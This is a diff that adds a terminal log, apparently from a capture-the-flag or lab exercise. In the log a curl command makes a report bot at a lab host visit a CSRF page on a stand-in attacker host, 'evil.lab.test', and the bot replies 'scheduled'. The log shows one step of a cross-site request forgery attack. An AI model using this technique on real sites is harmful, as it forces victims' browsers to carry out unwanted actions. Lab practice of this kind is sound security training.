@@ -1,0 +1,13 @@
+└─$ curl 'http://bot.lab.test:8080/report?url=http%3A%2F%2Fevil.lab.test%3A8000%2Fcsrf.html'
+sleep 8
+
+  % Total    % Received % Xferd  Average Speed  Time    Time    Time   Current
+                                 Dload  Upload  Total   Spent   Left   Speed
+
+  0      0   0      0   0      0      0      0                              0
+100     10 100     10   0      0    966      0                              0
+100     10 100     10   0      0    958      0                              0
+100     10 100     10   0      0    953      0                              0
+scheduled
+
+[0]
